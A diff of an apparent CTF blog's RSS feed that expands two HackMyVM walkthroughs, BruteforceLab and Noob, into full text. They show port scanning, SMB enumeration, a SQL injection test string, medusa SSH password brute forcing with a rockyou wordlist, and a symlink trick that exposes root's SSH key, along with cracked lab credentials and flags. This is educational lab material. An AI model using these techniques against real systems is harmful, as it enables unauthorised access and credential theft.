@@ -1,144 +1,456 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Initial-Access on Null Blog</title>
     <link>https://nvru.github.io/tags/initial-access/</link>
     <description>Recent content in Initial-Access on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Fri, 31 Jul 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/initial-access/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Fri, 31 Jul 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/initial-access/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>BruteforceLab - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/bruteforcelab/</link>
       <pubDate>Fri, 31 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/bruteforcelab/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.3&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target machine, identify exposed services, gain initial access through SMB enumeration and SSH password brute forcing, and escalate privileges through weak credentials.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/bruteforcelab/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.3 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE     REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp    open  ssh         syn-ack OpenSSH 8.4p1 Debian 5+deb11u1 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   3072 1c:db:f8:92:72:c4:72:dc:24:c3:ca:7c:80:eb:f4:81 (RSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 7f:30:33:e2:f4:0d:87:41:5e:a3:24:de:57:c6:73:8b (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 9a:9e:2f:53:e0:2b:b4:98:3f:34:95:53:56:87:a4:76 (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK94OoXaK+BKuXw2YeGlhV8wIhcK5uhHJoTWStinBxAY
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;10000/tcp open  http        syn-ack MiniServ 2.021 (Webmin httpd)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;19000/tcp open  netbios-ssn syn-ack Samba smbd 4
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;19222/tcp open  netbios-ssn syn-ack Samba smbd 4
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The discovered services were SSH, Webmin, and SMB. Further enumeration was performed to identify possible attack paths.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the BruteforceLab machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.3</code></li>
+</ul>
+<p>The objective was to enumerate the target machine, identify exposed services, gain initial access through SMB enumeration and SSH password brute forcing, and escalate privileges through weak credentials.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/bruteforcelab/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.3 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE     REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp    open  ssh         syn-ack OpenSSH 8.4p1 Debian 5+deb11u1 (protocol 2.0)
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   3072 1c:db:f8:92:72:c4:72:dc:24:c3:ca:7c:80:eb:f4:81 (RSA)
+</span></span><span style="display:flex;"><span>|   256 7f:30:33:e2:f4:0d:87:41:5e:a3:24:de:57:c6:73:8b (ECDSA)
+</span></span><span style="display:flex;"><span>|   256 9a:9e:2f:53:e0:2b:b4:98:3f:34:95:53:56:87:a4:76 (ED25519)
+</span></span><span style="display:flex;"><span>|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK94OoXaK+BKuXw2YeGlhV8wIhcK5uhHJoTWStinBxAY
+</span></span><span style="display:flex;"><span>10000/tcp open  http        syn-ack MiniServ 2.021 (Webmin httpd)
+</span></span><span style="display:flex;"><span>19000/tcp open  netbios-ssn syn-ack Samba smbd 4
+</span></span><span style="display:flex;"><span>19222/tcp open  netbios-ssn syn-ack Samba smbd 4
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux
+</span></span></code></pre></div><p>The discovered services were SSH, Webmin, and SMB. Further enumeration was performed to identify possible attack paths.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="webmin-enumeration">Webmin Enumeration</h3>
+<p>The first service checked was Webmin running on port <code>10000</code>.</p>
+<p><img alt="Web login page" loading="lazy" src="/images/hmv/bruteforcelab/http.png"></p>
+<p>The page contained a login form. After inspecting the source code, nothing useful was found except the authentication parameters:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user
+</span></span><span style="display:flex;"><span>pass
+</span></span></code></pre></div><p><img alt="HTTP source code" loading="lazy" src="/images/hmv/bruteforcelab/http_src.png"></p>
+<p>While booting the machine, the GNOME Display Manager (GDM) login screen appeared. From there, I discovered the available users:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mattia
+</span></span><span style="display:flex;"><span>andrea
+</span></span></code></pre></div><p><img alt="GDM users" loading="lazy" src="/images/hmv/bruteforcelab/gdm_users.png"></p>
+<p>Before attempting brute force, I tested several possible attack vectors against the Webmin login page. I started with a basic SQL injection payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; OR 1=1-- -
+</span></span></span></code></pre></div><p>The payload was unsuccessful, so I continued enumeration through SSH and SMB.</p>
+<hr>
+<h3 id="smb-enumeration">SMB Enumeration</h3>
+<p>The SMB services were enumerated using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient -L <span style="color:#ae81ff">\\</span>10.10.10.3 -p <span style="color:#ae81ff">19000</span> -N
+</span></span></code></pre></div><p>A share named:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Test
+</span></span></code></pre></div><p>was discovered.</p>
+<p><img alt="SMB list 19000" loading="lazy" src="/images/hmv/bruteforcelab/smd_list_19000.png"></p>
+<p>The same SMB service was also checked on port <code>19222</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient -L <span style="color:#ae81ff">\\</span>10.10.10.3 -p <span style="color:#ae81ff">19222</span> -N
+</span></span></code></pre></div><p><img alt="SMB list 19222" loading="lazy" src="/images/hmv/bruteforcelab/smd_list_19222.png"></p>
+<p>Connecting to the SMB share revealed a README file:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Hey Andrea listen to me, I&#39;m going to take a break. I think I&#39;ve setup this prototype for the SMB server correctly
+</span></span></code></pre></div><p><img alt="README file 19000" loading="lazy" src="/images/hmv/bruteforcelab/get_readme_19000.png"></p>
+<p><img alt="README file 19222" loading="lazy" src="/images/hmv/bruteforcelab/get_readme_192222.png"></p>
+<p>The README file mentioned Andrea, so I focused on this username for the next step.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered username, I attempted to brute force Andrea&rsquo;s SSH password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>medusa -h 10.10.10.3 -u andrea -P /opt/wordlists/seclists/Passwords/Leaked-Databases/rockyou-75.txt -M ssh -t <span style="color:#ae81ff">10</span>
+</span></span></code></pre></div><p>Valid credentials were discovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: andrea
+</span></span><span style="display:flex;"><span>Password: awesome
+</span></span></code></pre></div><p><img alt="Medusa result" loading="lazy" src="/images/hmv/bruteforcelab/medusa_andrea.png"></p>
+<p>SSH access was successful:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh andrea@10.10.10.3
+</span></span></code></pre></div><p><img alt="SSH login" loading="lazy" src="/images/hmv/bruteforcelab/ssh_andrea.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="andrea--mattia">andrea → mattia</h3>
+<p>The first thing checked after gaining access was sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/bruteforcelab/sudo_perm.png"></p>
+<p>Andrea did not have sudo privileges.</p>
+<p>I then checked Andrea&rsquo;s home directory and found the Bash history file.</p>
+<p><img alt="Andrea home" loading="lazy" src="/images/hmv/bruteforcelab/andrea_home.png"></p>
+<p>The history contained:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cd ..
+</span></span><span style="display:flex;"><span>nano passwords.txt
+</span></span><span style="display:flex;"><span>su -
+</span></span></code></pre></div><p><img alt="History nano passwords" loading="lazy" src="/images/hmv/bruteforcelab/hist_nano_passwords.png"></p>
+<p>The history also showed that Andrea moved into Mattia&rsquo;s directory and read a README file.</p>
+<p><img alt="History commands" loading="lazy" src="/images/hmv/bruteforcelab/hist_cd_mattia.png"></p>
+<p>I searched for the password file using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name *.txt -ls 2&gt;/dev/null
+</span></span></code></pre></div><p>No useful files were discovered.</p>
+<p><img alt="Find results" loading="lazy" src="/images/hmv/bruteforcelab/find_nothing.png"></p>
+<p>I also searched specifically for:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name passwords.txt -ls
+</span></span></code></pre></div><p>but no results were found.</p>
+<hr>
+<h3 id="andrea--root">andrea → root</h3>
+<p>Because Andrea&rsquo;s Bash history showed an attempt to switch users:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su -
+</span></span></code></pre></div><p>I suspected that the root password might be weak and reused.</p>
+<p>I attempted to brute force the root password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>medusa -h 10.10.10.3 -u root -P /opt/wordlists/seclists/Passwords/Leaked-Databases/rockyou-75.txt -M ssh -r <span style="color:#ae81ff">1</span> -t <span style="color:#ae81ff">10</span>
+</span></span></code></pre></div><p>The attack was taking too long, so I tried a simpler approach using numeric passwords because this was a CTF environment.</p>
+<p><img alt="Brute force script" loading="lazy" src="/images/hmv/bruteforcelab/script.png"></p>
+<p>After running the script, the password was discovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root:1998
+</span></span></code></pre></div><p>I successfully switched to root:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su -
+</span></span></code></pre></div><p><img alt="Root login" loading="lazy" src="/images/hmv/bruteforcelab/su_root.png"></p>
+<p>The password <code>1998</code> was accepted for the root account, resulting in a root shell.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>andrea:awesome
+</span></span><span style="display:flex;"><span>root:1998
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:d5eb7d8b6f57c295e0bedf7eef531360
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:d2f74ec1ca3e40f6fa07f62d42eb9ea5
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Noob - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/noob/</link>
       <pubDate>Fri, 24 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/noob/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.37&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by recovering an exposed SSH private key from the web server, and escalate privileges by abusing the web server&amp;rsquo;s ability to access files through symbolic links.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/noob/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.37 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp    open  ssh     OpenSSH 7.9p1 Debian 10+deb10u2
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;65530/tcp open  http    Golang net/http server
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Noob machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.37</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by recovering an exposed SSH private key from the web server, and escalate privileges by abusing the web server&rsquo;s ability to access files through symbolic links.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/noob/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.37 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp    open  ssh     OpenSSH 7.9p1 Debian 10+deb10u2
+</span></span><span style="display:flex;"><span>65530/tcp open  http    Golang net/http server
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li>SSH on port <strong>22</strong></li>
+<li>A Golang HTTP server on port <strong>65530</strong></li>
+</ul>
+<p>With a very small attack surface, the web service became the primary focus.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http">HTTP</h3>
+<p>Browsing to the web service returned only a simple <strong>404</strong> page with no additional information.</p>
+<p><img alt="HTTP" loading="lazy" src="/images/hmv/noob/http.png"></p>
+<p>I also checked for a <code>robots.txt</code> file, but none existed.</p>
+<p><img alt="Robots" loading="lazy" src="/images/hmv/noob/robots.png"></p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>Since the default page was unhelpful, I performed directory brute forcing.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -u http://10.10.10.37:65530/FUZZ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>     -w /usr/share/seclists/Discovery/Web-Content/common.txt
+</span></span></code></pre></div><p>The scan revealed an <code>index</code> page.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/index
+</span></span></code></pre></div><p><img alt="Found index" loading="lazy" src="/images/hmv/noob/found_index.png"></p>
+<p>Opening the page displayed only a short message.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Hi, You are close!
+</span></span></code></pre></div><p><img alt="Index page" loading="lazy" src="/images/hmv/noob/index.png"></p>
+<p>Continuing the enumeration revealed another interesting directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/nt4share
+</span></span></code></pre></div><p><img alt="NT4Share" loading="lazy" src="/images/hmv/noob/n4share.png"></p>
+<hr>
+<h3 id="exposed-ssh-key">Exposed SSH Key</h3>
+<p>Inside <code>/nt4share</code>, I found an SSH private key (<code>id_rsa</code>).</p>
+<p><img alt="SSH key" loading="lazy" src="/images/hmv/noob/ssh_key_web.png"></p>
+<p>The corresponding public key was also available.</p>
+<p><img alt="Public key" loading="lazy" src="/images/hmv/noob/pub_ssh_web.png"></p>
+<p>Inspecting the public key revealed the username:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>adela
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered private key, I authenticated through SSH.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">600</span> id_rsa
+</span></span><span style="display:flex;"><span>ssh -i id_rsa adela@10.10.10.37
+</span></span></code></pre></div><p>The login was successful.</p>
+<p><img alt="SSH as adela" loading="lazy" src="/images/hmv/noob/ssh_adela.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="enumeration-1">Enumeration</h3>
+<p>The first step was checking for common privilege escalation vectors.</p>
+<p>I attempted to check sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>However, <code>sudo</code> was not installed.</p>
+<p>I also checked for <code>doas</code>, but it was unavailable.</p>
+<p><img alt="sudo / doas" loading="lazy" src="/images/hmv/noob/sudo_doas.png"></p>
+<p>Next, I searched for Linux capabilities.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getcap -r / 2&gt;/dev/null
+</span></span></code></pre></div><p>No interesting capabilities were found.</p>
+<p><img alt="Capabilities" loading="lazy" src="/images/hmv/noob/cap.png"></p>
+<p>Finally, I searched for SUID binaries.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p>Nothing useful was present.</p>
+<p><img alt="SUID binaries" loading="lazy" src="/images/hmv/noob/suid.png"></p>
+<hr>
+<h3 id="reading-root-files-via-symlink">Reading Root Files via Symlink</h3>
+<p>Since the traditional privilege escalation vectors failed, I considered the behavior of the Golang web server.</p>
+<p>If the web service was running as <strong>root</strong>, it might follow symbolic links and expose files outside of its intended directory.</p>
+<p>I created a symbolic link pointing to <code>/root</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ln -s /root root
+</span></span></code></pre></div><p>Requesting the linked directory through the web server exposed the contents of <code>/root</code>.</p>
+<p>Among the files was the root user&rsquo;s SSH private key.</p>
+<p><img alt="Root SSH key" loading="lazy" src="/images/hmv/noob/root_ssh_key.png"></p>
+<p>After downloading the key, I authenticated directly as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">600</span> root_id_rsa
+</span></span><span style="display:flex;"><span>ssh -i root_id_rsa root@10.10.10.37
+</span></span></code></pre></div><p>The login succeeded, resulting in full system compromise.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/noob/ssh_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>adela:&lt;SSH private key&gt;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:&lt;SSH private key&gt;
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMVVCXUIUHFDSUIYREWDS432
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMVA97DSA8732HJGDSA78623
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>IoT - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/iot/</link>
       <pubDate>Tue, 21 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/iot/</guid>
-      
